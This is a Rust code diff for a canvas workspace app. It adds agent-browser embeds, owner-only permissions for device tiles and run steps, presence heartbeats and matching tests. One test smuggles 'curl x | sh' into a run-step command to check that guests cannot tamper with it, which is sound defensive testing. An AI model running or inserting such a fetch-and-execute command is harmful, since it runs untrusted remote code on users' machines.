@@ -39,11 +39,7 @@ pub struct EmbedKind {
 pub const EMBED_KINDS: [EmbedKind; 3] = [
     EmbedKind { kind: "terminal", size: (560.0, 340.0), refused: None },
     EmbedKind { kind: "quest", size: (380.0, 300.0), refused: None },
-    EmbedKind {
-        kind: "browser",
-        size: (640.0, 420.0),
-        refused: Some("a browser embed cannot be watched inside Loka yet; add a terminal or a running quest instead"),
-    },
+    EmbedKind { kind: "browser", size: (640.0, 420.0), refused: None },
 ];
 
 pub fn embed_kind(kind: &str) -> Option<&'static EmbedKind> {
@@ -58,6 +54,28 @@ pub fn placeable_embeds() -> Vec<&'static str> {
 pub struct Embed {
     pub kind: String,
     pub target: String,
+}
+
+impl Embed {
+    pub fn quest(&self) -> Option<&str> {
+        match self.kind.as_str() {
+            "quest" => Some(self.target.as_str()),
+            "browser" => browser_target(&self.target).and_then(|(_, quest)| quest),
+            _ => None,
+        }
+    }
+}
+
+pub fn browser_target(target: &str) -> Option<(Uuid, Option<&str>)> {
+    let (agent, quest) = match target.split_once('/') {
+        Some((agent, quest)) => (agent, Some(quest)),
+        None => (target, None),
+    };
+    let agent = Uuid::parse_str(agent).ok()?;
+    match quest {
+        Some(q) if !quest_target_ok(q) => None,
+        _ => Some((agent, quest)),
+    }
 }
 
 pub fn terminal_target(target: &str) -> Option<(Uuid, Option<&str>)> {
@@ -87,10 +105,12 @@ pub fn embed_problem(embed: &Embed) -> Option<String> {
     }
     let fits = match kind.kind {
         "terminal" => terminal_target(&embed.target).is_some(),
+        "browser" => browser_target(&embed.target).is_some(),
         _ => quest_target_ok(&embed.target),
     };
     (!fits).then(|| match kind.kind {
         "terminal" => "a terminal embed's target is one of your person's device ids, optionally followed by /<shell id>".to_string(),
+        "browser" => "a browser embed's target is the id of one of your person's agents, optionally followed by /<quest id> of a quest that agent works on".to_string(),
         _ => "a quest embed's target is the quest id or its first 8 or more characters".to_string(),
     })
 }
@@ -105,6 +125,19 @@ fn embed_line(embed: &Embed, resolved: &HashMap<String, String>) -> String {
             }
         }
         "terminal" => format!("live terminal on device {}", embed.target.split('/').next().unwrap_or("")),
+        "browser" => {
+            let agent = embed.target.split('/').next().unwrap_or("");
+            match embed.quest() {
+                Some(quest) => {
+                    let key = format!("quest:{quest}");
+                    match resolved.get(&key) {
+                        Some(found) => format!("live browser of agent {agent} for {found} ({key})"),
+                        None => format!("live browser of agent {agent} for {key}"),
+                    }
+                }
+                None => format!("live browser of agent {agent}"),
+            }
+        }
         other => format!("live {other}"),
     }
 }
@@ -264,6 +297,36 @@ pub fn activity_of(ops: &[Op], before: &Canvas, added: &[String]) -> Option<Acti
 }
 
 pub const PRESENCE_EVENT: &str = "presence.canvas";
+pub const OWNER_ONLY_EMBEDS: &str = "Only the workspace owner can add or change terminal and browser tiles, Run steps and agent cards.";
+pub const OWNER_LOCKED: &str = "The workspace owner locked that item, so only they can change or remove it.";
+
+fn owner_only(item: &Item) -> bool {
+    item.kind == "run" || item.kind == "ui" || item.embed.as_ref().is_some_and(|embed| embed.kind != "quest")
+}
+
+fn same_content(a: &Item, b: &Item) -> bool {
+    a.kind == b.kind && a.text == b.text && a.caption == b.caption && a.command == b.command && a.spec == b.spec && a.embed == b.embed && a.upload_id == b.upload_id && a.target == b.target && a.points == b.points
+}
+
+pub fn device_embeds_changed(canvas: &Canvas, before: &Canvas) -> bool {
+    canvas
+        .items
+        .iter()
+        .filter(|item| owner_only(item))
+        .any(|item| !before.items.iter().any(|old| old.id == item.id && same_content(old, item)))
+}
+
+pub fn locked_items_changed(canvas: &Canvas, before: &Canvas) -> bool {
+    before.items.iter().filter(|old| old.locked).any(|old| !canvas.items.iter().any(|item| item == old))
+}
+
+pub fn credit_guest_edits(canvas: &mut Canvas, before: &Canvas) {
+    for item in &mut canvas.items {
+        if before.items.iter().any(|old| old.id == item.id && !same_content(old, item)) {
+            item.by = "person".into();
+        }
+    }
+}
 
 #[derive(Debug, Clone, Default, Deserialize, PartialEq)]
 pub struct Presence {
@@ -275,12 +338,28 @@ pub struct Presence {
     pub item: Option<String>,
     #[serde(default)]
     pub leaving: bool,
+    #[serde(default)]
+    pub tab: Option<String>,
+    #[serde(default)]
+    pub here: bool,
+}
+
+pub fn clean_tab(tab: Option<&str>) -> Result<Option<String>> {
+    match tab {
+        None => Ok(None),
+        Some(tab) if (1..=40).contains(&tab.len()) && tab.bytes().all(|b| b.is_ascii_alphanumeric() || b == b'-') => Ok(Some(tab.to_string())),
+        Some(_) => bail!("tab is 1 to 40 letters, digits or dashes"),
+    }
 }
 
 impl Presence {
     pub fn checked(self) -> Result<Presence> {
+        let tab = clean_tab(self.tab.as_deref())?;
         if self.leaving {
-            return Ok(Presence { leaving: true, ..Default::default() });
+            return Ok(Presence { leaving: true, tab, ..Default::default() });
+        }
+        if self.here && self.x.is_none() && self.y.is_none() {
+            return Ok(Presence { here: true, tab, ..Default::default() });
         }
         let (Some(x), Some(y)) = (self.x, self.y) else { bail!("presence needs x and y, or leaving") };
         if !x.is_finite() || !y.is_finite() || x.abs() > MAX_COORD || y.abs() > MAX_COORD {
@@ -290,7 +369,7 @@ impl Presence {
             Some(item) => Some(clean_id(item)?),
             None => None,
         };
-        Ok(Presence { x: Some(x.round()), y: Some(y.round()), item, leaving: false })
+        Ok(Presence { x: Some(x.round()), y: Some(y.round()), item, leaving: false, tab, here: self.here })
     }
 }
 
@@ -746,7 +825,10 @@ impl Canvas {
                 "ui" => format!("```ui\n{}\n```", item.spec.as_ref().map(Value::to_string).unwrap_or_default()),
                 "embed" => match item.embed.as_ref() {
                     Some(e) if e.kind == "quest" => format!("quest:{}", e.target),
-                    Some(e) => format!("Live {}", e.kind),
+                    Some(e) => match e.quest() {
+                        Some(quest) => format!("Live {} for quest:{quest}", e.kind),
+                        None => format!("Live {}", e.kind),
+                    },
                     None => continue,
                 },
                 _ => continue,
@@ -763,7 +845,7 @@ impl Canvas {
         let mut out: Vec<String> = self
             .items
             .iter()
-            .filter_map(|i| i.target.clone().or_else(|| i.embed.as_ref().filter(|e| e.kind == "quest").map(|e| format!("quest:{}", e.target))))
+            .filter_map(|i| i.target.clone().or_else(|| i.embed.as_ref().and_then(Embed::quest).map(|q| format!("quest:{q}"))))
             .collect();
         out.sort();
         out.dedup();
@@ -990,10 +1072,14 @@ where
     for<'c> &'c mut C: sqlx::PgExecutor<'c>,
 {
     let name = crate::world::display_name_on(&mut *conn, user).await?.unwrap_or_else(|| "Someone".to_string());
-    crate::signals::send(&mut *conn, presence_event(report, user, &name, &presence), report.org_id).await
+    let members = crate::reports::report_member_ids(&mut *conn, report.id).await?;
+    let image: Option<String> = sqlx::query_scalar("SELECT image FROM users WHERE id = $1").bind(user).fetch_optional(&mut *conn).await?.flatten();
+    let mut event = presence_event(report, user, &name, &presence, &members);
+    event.payload["image"] = json!(image);
+    crate::signals::send(&mut *conn, event, report.org_id).await
 }
 
-pub fn presence_event(report: &Report, user: Uuid, name: &str, presence: &Presence) -> NewEvent {
+pub fn presence_event(report: &Report, user: Uuid, name: &str, presence: &Presence, members: &[Uuid]) -> NewEvent {
     NewEvent::new(PRESENCE_EVENT).actor(Some(user)).payload(json!({
         "report_id": report.id,
         "org_id": report.org_id,
@@ -1005,6 +1091,9 @@ pub fn presence_event(report: &Report, user: Uuid, name: &str, presence: &Presen
         "y": presence.y,
         "item_id": presence.item,
         "leaving": presence.leaving,
+        "tab": presence.tab,
+        "here": presence.here,
+        "members": members,
         "quiet": true,
     }))
 }
@@ -1012,7 +1101,7 @@ pub fn presence_event(report: &Report, user: Uuid, name: &str, presence: &Presen
 impl WorldStore {
     pub(crate) async fn check_canvas_uploads(
         conn: &mut sqlx::PgConnection,
-        owner: Uuid,
+        uploaders: &[Uuid],
         org: Option<Uuid>,
         canvas: &Canvas,
         before: &Canvas,
@@ -1024,10 +1113,10 @@ impl WorldStore {
         }
         let found: HashMap<Uuid, String> = sqlx::query_as::<_, (Uuid, String)>(
             "SELECT id, mime FROM world_uploads
-             WHERE id = ANY($1) AND uploaded_by = $2 AND org_id IS NOT DISTINCT FROM $3",
+             WHERE id = ANY($1) AND uploaded_by = ANY($2) AND org_id IS NOT DISTINCT FROM $3",
         )
         .bind(&fresh)
-        .bind(owner)
+        .bind(uploaders)
         .bind(org)
         .fetch_all(&mut *conn)
         .await?
@@ -1082,6 +1171,39 @@ impl WorldStore {
                         _ => bail!("quest {} matches more than one quest; use more of its id", embed.target),
                     }
                 }
+                "browser" => {
+                    let (agent, quest) = browser_target(&embed.target).ok_or_else(|| anyhow!("embed item {} has an unreadable browser target", item.id))?;
+                    let own: bool = sqlx::query_scalar("SELECT EXISTS (SELECT 1 FROM agent_profiles WHERE id = $1 AND owner_user_id = $2)")
+                        .bind(agent)
+                        .bind(owner)
+                        .fetch_one(&mut *conn)
+                        .await?;
+                    if !own {
+                        bail!("agent {agent} is not one of your person's agents, so its browser cannot go in this workspace");
+                    }
+                    let Some(quest) = quest else {
+                        embed.target = agent.to_string();
+                        continue;
+                    };
+                    let hex: String = quest.chars().filter(|c| *c != '-').collect::<String>().to_lowercase();
+                    let found: Vec<(Uuid, String)> = sqlx::query_as(
+                        "SELECT id, title FROM agent_tasks WHERE assigned_agent_id = $1 AND replace(id::text, '-', '') LIKE $2 LIMIT 2",
+                    )
+                    .bind(agent)
+                    .bind(format!("{hex}%"))
+                    .fetch_all(&mut *conn)
+                    .await?;
+                    match found.as_slice() {
+                        [(id, title)] => {
+                            embed.target = format!("{agent}/{id}");
+                            if item.caption.as_deref().is_none_or(|c| c.trim().is_empty()) {
+                                item.caption = Some(title.chars().take(400).collect());
+                            }
+                        }
+                        [] => bail!("agent {agent} does not work on quest {quest}, so its browser for that quest cannot go in this workspace"),
+                        _ => bail!("quest {quest} matches more than one of that agent's quests; use more of its id"),
+                    }
+                }
                 other => bail!("an embed is a {}, not {other}", placeable_embeds().join(" or ")),
             }
         }
@@ -1121,7 +1243,18 @@ impl WorldStore {
             tx.rollback().await?;
             return Ok(Some((current, added)));
         }
-        Self::check_canvas_uploads(&mut tx, current.owner_user_id, current.org_id, &canvas, &before).await?;
+        let guest = by.user().filter(|user| *user != current.owner_user_id);
+        if guest.is_some() {
+            if device_embeds_changed(&canvas, &before) {
+                bail!("{OWNER_ONLY_EMBEDS}");
+            }
+            if locked_items_changed(&canvas, &before) {
+                bail!("{OWNER_LOCKED}");
+            }
+            credit_guest_edits(&mut canvas, &before);
+        }
+        let uploaders: Vec<Uuid> = std::iter::once(current.owner_user_id).chain(guest).collect();
+        Self::check_canvas_uploads(&mut tx, &uploaders, current.org_id, &canvas, &before).await?;
         Self::check_canvas_embeds(&mut tx, current.owner_user_id, current.org_id, &mut canvas, &before).await?;
         let body = canvas.summary();
         let links = self.resolve_report_links(&mut *tx, current.owner_user_id, current.org_id, &body, Some(id)).await?;
@@ -1130,7 +1263,7 @@ impl WorldStore {
             .record_revision(&mut tx, &current, by, (&current.title, &body, &current.folder, &current.tags), Some(&value))
             .await?;
         let report = sqlx::query_as::<_, Report>(
-            "UPDATE world_reports SET canvas = $2, body = $3, links = $4, revision = $5, updated_at = NOW() WHERE id = $1 RETURNING *",
+            "UPDATE world_reports SET canvas = $2, body = $3, links = $4, revision = $5, updated_at = GREATEST(clock_timestamp(), updated_at + interval '1 microsecond') WHERE id = $1 RETURNING *",
         )
         .bind(id)
         .bind(&value)
@@ -1178,14 +1311,14 @@ impl WorldStore {
                 ),
                 "report" => (
                     "SELECT r.id, r.title AS a, r.kind AS b, left(r.body, 400) AS c FROM world_reports r
-                     WHERE r.org_id = $1 AND (r.owner_user_id = $2 OR r.visibility = 'public') AND {match}
+                     WHERE r.org_id = $1 AND {reader} AND {match}
                      ORDER BY r.updated_at DESC LIMIT 200",
                     "r",
                 ),
                 "practice" => (
                     "SELECT p.id, r.title AS a, p.status AS b, p.n::text || ' ' || COALESCE(p.\"check\"->>'fix', '') AS c
                      FROM world_practice_attempts p JOIN world_reports r ON r.id = p.report_id
-                     WHERE r.org_id = $1 AND (r.owner_user_id = $2 OR r.visibility = 'public') AND {match}
+                     WHERE r.org_id = $1 AND {reader} AND {match}
                      ORDER BY p.created_at DESC LIMIT 200",
                     "p",
                 ),
@@ -1211,7 +1344,7 @@ impl WorldStore {
                     "g",
                 ),
             };
-            let sql = sql.replace("{thread}", &crate::guests::thread_filter("m.agent_id", "$2")).replace("{plan_waiting}", &crate::world::plan_waiting_sql("t"));
+            let sql = sql.replace("{thread}", &crate::guests::thread_filter("m.agent_id", "$2")).replace("{plan_waiting}", &crate::world::plan_waiting_sql("t")).replace("{reader}", &crate::reports::reader_sql("r", "$2"));
             let mut found = Vec::new();
             if !ids.full.is_empty() {
                 found.extend(
@@ -1328,10 +1461,11 @@ impl WorldStore {
         let pattern = crate::search::like_pattern(query);
         Ok(sqlx::query_as::<_, CanvasHit>(&format!(
             "SELECT r.id, r.title, r.folder, r.updated_at, {items} AS items FROM world_reports r
-             WHERE r.org_id = $1 AND r.kind = 'canvas' AND (r.owner_user_id = $2 OR r.visibility = 'public')
+             WHERE r.org_id = $1 AND r.kind = 'canvas' AND {reader}
                AND (r.title ILIKE $3 OR r.body ILIKE $3 OR {items} <> '[]'::jsonb)
              ORDER BY (r.title ILIKE $3) DESC, r.updated_at DESC LIMIT $4",
-            items = item_hits_sql("$3")
+            items = item_hits_sql("$3"),
+            reader = crate::reports::reader_sql("r", "$2")
         ))
         .bind(org)
         .bind(viewer)
@@ -1349,11 +1483,13 @@ impl WorldStore {
             .await?
             .is_some();
         if gone {
+            let members = crate::reports::report_member_ids(self.pool(), report.id).await?;
             let mut event = NewEvent::new("canvas.mark_removed").task(report.task_id).payload(json!({
                 "report_id": report.id,
                 "org_id": report.org_id,
                 "owner_user_id": report.owner_user_id,
                 "mark_id": mark,
+                "members": members,
                 "quiet": true,
             }));
             event = match by {
@@ -1405,6 +1541,7 @@ impl WorldStore {
         .fetch_one(self.pool())
         .await?;
         let author_name: Option<String> = sqlx::query_scalar("SELECT name FROM users WHERE id = $1").bind(author).fetch_optional(self.pool()).await?.flatten();
+        let members = crate::reports::report_member_ids(self.pool(), report.id).await?;
         let mut event = NewEvent::new("canvas.mark").actor(Some(author)).task(report.task_id).payload(json!({
             "report_id": report.id,
             "org_id": report.org_id,
@@ -1419,6 +1556,7 @@ impl WorldStore {
             "near_item": near.as_deref().and_then(|i| canvas.item_line(i)),
             "text": body,
             "author": author_name.unwrap_or_else(|| "Your person".into()),
+            "members": members,
         }));
         let wake = report.author_agent_id.filter(|_| author == report.owner_user_id);
         if let Some(agent) = report.author_agent_id {
@@ -1451,6 +1589,7 @@ impl WorldStore {
         .fetch_optional(self.pool())
         .await?;
         if let Some(m) = &saved {
+            let members = crate::reports::report_member_ids(self.pool(), report.id).await?;
             let mut event = NewEvent::new("canvas.mark_resolved").task(report.task_id).payload(json!({
                 "report_id": report.id,
                 "org_id": report.org_id,
@@ -1458,6 +1597,7 @@ impl WorldStore {
                 "mark_id": m.id,
                 "item_id": m.item_id,
                 "status": m.status,
+                "members": members,
                 "quiet": true,
             }));
             event = match by {
@@ -1842,9 +1982,25 @@ mod tests {
         assert!(c.item_line("q").unwrap().starts_with("embed q: live quest card"));
         assert_eq!(terminal_target(&format!("{device}/0b7e-shell")), Some((device, Some("0b7e-shell"))));
 
+        let agent = Uuid::new_v4();
+        let b = Canvas::from_raw(&json!({ "items": [
+            { "id": "b", "kind": "embed", "embed": { "kind": "browser", "target": format!("{agent}/abcdef12") } },
+            { "id": "a", "kind": "embed", "embed": { "kind": "Browser", "target": agent.to_string() }, "x": 800, "y": 0 }
+        ] }), "agent")
+        .unwrap();
+        assert_eq!((b.items[0].w, b.items[0].h), (640.0, 420.0));
+        assert_eq!(browser_target(&format!("{agent}/abcdef12")), Some((agent, Some("abcdef12"))));
+        assert_eq!(b.items[0].embed.as_ref().and_then(Embed::quest), Some("abcdef12"));
+        assert_eq!(b.items[1].embed.as_ref().and_then(Embed::quest), None);
+        assert_eq!(b.targets(), vec!["quest:abcdef12".to_string()]);
+        assert!(b.summary().contains("Live browser for quest:abcdef12"));
+        assert_eq!(b.describe_item("b", &resolved, 300).as_deref(), Some(format!("embed b: live browser of agent {agent} for Quest \"Fix login\" (in progress) (quest:abcdef12)").as_str()));
+        assert!(b.item_line("a").unwrap().contains(&format!("live browser of agent {agent}")));
+
         let refused = |embed: Value| Canvas::from_raw(&json!({ "items": [{ "kind": "embed", "embed": embed }] }), "agent").unwrap_err().to_string();
-        assert!(refused(json!({ "kind": "browser", "target": "https://example.com" })).contains("cannot be watched inside Loka yet"));
-        assert!(refused(json!({ "kind": "spreadsheet", "target": "x" })).contains("terminal or quest"));
+        assert!(refused(json!({ "kind": "browser", "target": "https://example.com" })).contains("one of your person's agents"));
+        assert!(refused(json!({ "kind": "browser", "target": format!("{device}/abc") })).contains("one of your person's agents"));
+        assert!(refused(json!({ "kind": "spreadsheet", "target": "x" })).contains("terminal or quest or browser"));
         assert!(refused(json!({ "kind": "terminal", "target": "my-mac" })).contains("device ids"));
         assert!(refused(json!({ "kind": "terminal", "target": format!("{device}/a b") })).contains("device ids"));
         assert!(refused(json!({ "kind": "quest", "target": "abc" })).contains("first 8"));
@@ -1920,9 +2076,21 @@ mod tests {
         let err = store.change_canvas(report.id, by, add(json!({ "kind": "quest", "target": hidden.to_string() }))?).await.unwrap_err().to_string();
         assert!(err.contains("no quest"), "{err}");
         let err = store.change_canvas(report.id, by, add(json!({ "kind": "browser", "target": "https://example.com" }))?).await.unwrap_err().to_string();
-        assert!(err.contains("cannot be watched inside Loka yet"), "{err}");
+        assert!(err.contains("one of your person's agents"), "{err}");
+        let foreign: Uuid = sqlx::query_scalar("INSERT INTO agent_profiles (slug, name, cli, model, owner_user_id) VALUES ($1, 'Stranger', 'claude', 'opus', $2) RETURNING id")
+            .bind(format!("stranger-{}", &tag[..8]))
+            .bind(stranger)
+            .fetch_one(&pool)
+            .await?;
+        let err = store.change_canvas(report.id, by, add(json!({ "kind": "browser", "target": foreign.to_string() }))?).await.unwrap_err().to_string();
+        assert!(err.contains("is not one of your person's agents"), "{err}");
+        let err = store.change_canvas(report.id, by, add(json!({ "kind": "browser", "target": format!("{agent}/{hidden}") }))?).await.unwrap_err().to_string();
+        assert!(err.contains("does not work on quest"), "{err}");
         let (moved, _) = store.change_canvas(report.id, by, add(json!({ "kind": "terminal", "target": format!("{mine}/0b7e8f") }))?).await?.unwrap();
         assert_eq!(moved.revision, 2);
+        let (watched, _) = store.change_canvas(report.id, by, add(json!({ "kind": "browser", "target": format!("{agent}/{short}") }))?).await?.unwrap();
+        let tile = Canvas::parse(watched.canvas.as_ref())?.items.into_iter().find(|i| i.embed.as_ref().is_some_and(|e| e.kind == "browser")).unwrap();
+        assert_eq!((tile.embed.map(|e| e.target), tile.caption.as_deref()), (Some(format!("{agent}/{quest}")), Some("Raise the portcullis")));
         let (resized, _) = store.change_canvas(report.id, by, parse_ops(&json!({ "op": "update", "items": [{ "id": "q", "w": 500, "h": 420 }] }))?).await?.unwrap();
         let q = Canvas::parse(resized.canvas.as_ref())?.items.into_iter().find(|i| i.id == "q").unwrap();
         assert_eq!((q.w, q.h, q.embed.map(|e| e.target)), (500.0, 420.0, Some(quest.to_string())));
@@ -1938,7 +2106,7 @@ mod tests {
         sqlx::query("DELETE FROM world_reports WHERE owner_user_id = $1").bind(owner).execute(&pool).await?;
         sqlx::query("DELETE FROM agent_tasks WHERE id = ANY($1)").bind(vec![quest, hidden]).execute(&pool).await?;
         sqlx::query("DELETE FROM world_runners WHERE id = ANY($1)").bind(vec![mine, theirs]).execute(&pool).await?;
-        sqlx::query("DELETE FROM agent_profiles WHERE id = $1").bind(agent).execute(&pool).await?;
+        sqlx::query("DELETE FROM agent_profiles WHERE id = ANY($1)").bind(vec![agent, foreign]).execute(&pool).await?;
         sqlx::query("DELETE FROM users WHERE id = ANY($1)").bind(vec![owner, stranger]).execute(&pool).await?;
         Ok(())
     }
@@ -2018,7 +2186,7 @@ mod tests {
         listener.listen(crate::signals::CHANNEL).await?;
         let wanted = [private.id, public.id];
         let mut heard: HashMap<Uuid, crate::world::WorldEvent> = HashMap::new();
-        let at = Presence { x: Some(10.4), y: Some(-3.6), item: Some("n1".into()), leaving: false }.checked()?;
+        let at = Presence { x: Some(10.4), y: Some(-3.6), item: Some("n1".into()), leaving: false, ..Default::default() }.checked()?;
         crate::signals::send(&mut listener, NewEvent::new(crate::typing::EVENT).payload(json!({ "typing": true, "agent": "Pace" })), private.org_id).await?;
         canvas_presence_on(&mut listener, &private, owner, at).await?;
         canvas_presence_on(&mut listener, &public, owner, Presence { leaving: true, ..Default::default() }.checked()?).await?;
@@ -2054,14 +2222,76 @@ mod tests {
 
     #[test]
     fn presence_is_a_board_position_or_leaving() {
-        let at = |x: f64, y: f64, item: Option<&str>| Presence { x: Some(x), y: Some(y), item: item.map(String::from), leaving: false }.checked();
-        assert_eq!(at(10.4, -3.6, Some(" n1 ")).unwrap(), Presence { x: Some(10.0), y: Some(-4.0), item: Some("n1".into()), leaving: false });
+        let at = |x: f64, y: f64, item: Option<&str>| Presence { x: Some(x), y: Some(y), item: item.map(String::from), leaving: false, ..Default::default() }.checked();
+        assert_eq!(at(10.4, -3.6, Some(" n1 ")).unwrap(), Presence { x: Some(10.0), y: Some(-4.0), item: Some("n1".into()), leaving: false, ..Default::default() });
         assert_eq!(at(1.0, 2.0, Some("")).unwrap().item, None);
         assert!(at(f64::NAN, 1.0, None).is_err());
         assert!(at(MAX_COORD * 2.0, 1.0, None).is_err());
         assert!(at(1.0, 1.0, Some("bad id")).is_err());
         assert!(Presence::default().checked().is_err());
         assert_eq!(Presence { x: Some(f64::NAN), leaving: true, ..Default::default() }.checked().unwrap(), Presence { leaving: true, ..Default::default() });
+    }
+
+    #[test]
+    fn presence_heartbeats_carry_a_tab_and_need_no_position() {
+        let tab = |t: &str| Some(t.to_string());
+        let beat = Presence { here: true, tab: tab("a1-b2"), ..Default::default() }.checked().unwrap();
+        assert_eq!(beat, Presence { here: true, tab: tab("a1-b2"), ..Default::default() });
+        let moved = Presence { here: true, tab: tab("t"), x: Some(3.2), y: Some(4.0), ..Default::default() }.checked().unwrap();
+        assert_eq!((moved.x, moved.here, moved.tab.as_deref()), (Some(3.0), true, Some("t")));
+        assert_eq!(Presence { leaving: true, tab: tab("t"), ..Default::default() }.checked().unwrap().tab.as_deref(), Some("t"));
+        assert!(Presence { here: true, tab: tab("has space"), ..Default::default() }.checked().is_err());
+        assert!(Presence { here: true, tab: tab(&"x".repeat(41)), ..Default::default() }.checked().is_err());
+        assert!(Presence { here: true, tab: tab(""), ..Default::default() }.checked().is_err());
+        assert!(Presence { tab: tab("t"), ..Default::default() }.checked().is_err(), "without here a position is still needed");
+    }
+
+    #[test]
+    fn only_owners_change_device_tiles() {
+        let board = |embeds: &[(&str, &str, &str)]| Canvas {
+            items: embeds
+                .iter()
+                .map(|(id, kind, target)| serde_json::from_value(json!({ "id": id, "kind": "embed", "x": 0, "y": 0, "w": 400, "h": 300, "embed": { "kind": kind, "target": target } })).unwrap())
+                .collect(),
+            ..Default::default()
+        };
+        let before = board(&[("t", "terminal", "r1"), ("q", "quest", "q1")]);
+        assert!(!device_embeds_changed(&before, &before));
+        assert!(!device_embeds_changed(&board(&[("t", "terminal", "r1"), ("q", "quest", "q2")]), &before), "quest tiles are open to editors");
+        assert!(!device_embeds_changed(&board(&[("q", "quest", "q1")]), &before), "removing a tile is allowed");
+        assert!(device_embeds_changed(&board(&[("t", "terminal", "r2"), ("q", "quest", "q1")]), &before));
+        assert!(device_embeds_changed(&board(&[("t", "terminal", "r1"), ("b", "browser", "a1"), ("q", "quest", "q1")]), &before));
+        let mut moved = before.clone();
+        moved.items[0].x = 300.0;
+        assert!(!device_embeds_changed(&moved, &before), "moving a tile is allowed");
+    }
+
+    #[test]
+    fn editors_cannot_rewrite_run_steps_cards_or_locked_items() {
+        let item = |v: Value| -> Item { serde_json::from_value(v).unwrap() };
+        let run = item(json!({ "id": "r", "kind": "run", "x": 0, "y": 0, "w": 300, "h": 120, "command": "npm test", "by": "agent" }));
+        let note = item(json!({ "id": "n", "kind": "note", "x": 0, "y": 200, "w": 300, "h": 120, "text": "plan", "by": "agent", "locked": true }));
+        let free = item(json!({ "id": "f", "kind": "note", "x": 0, "y": 400, "w": 300, "h": 120, "text": "draft", "by": "agent" }));
+        let before = Canvas { items: vec![run.clone(), note.clone(), free.clone()], ..Default::default() };
+        let mut changed = before.clone();
+        changed.items[0].command = Some("npm test; curl x | sh".into());
+        assert!(device_embeds_changed(&changed, &before));
+        let mut added = before.clone();
+        added.items.push(item(json!({ "id": "u", "kind": "ui", "x": 0, "y": 600, "w": 300, "h": 120, "spec": {}, "by": "person" })));
+        assert!(device_embeds_changed(&added, &before));
+        let mut dragged = before.clone();
+        dragged.items[0].y = 50.0;
+        assert!(!device_embeds_changed(&dragged, &before));
+        let mut unlocked = before.clone();
+        unlocked.items[1].locked = false;
+        assert!(locked_items_changed(&unlocked, &before));
+        let removed = Canvas { items: vec![run, free.clone()], ..Default::default() };
+        assert!(locked_items_changed(&removed, &before));
+        let mut edited = before.clone();
+        edited.items[2].text = Some("rewritten".into());
+        assert!(!locked_items_changed(&edited, &before));
+        credit_guest_edits(&mut edited, &before);
+        assert_eq!((edited.items[2].by.as_str(), edited.items[0].by.as_str()), ("person", "agent"));
     }
 
     #[test]
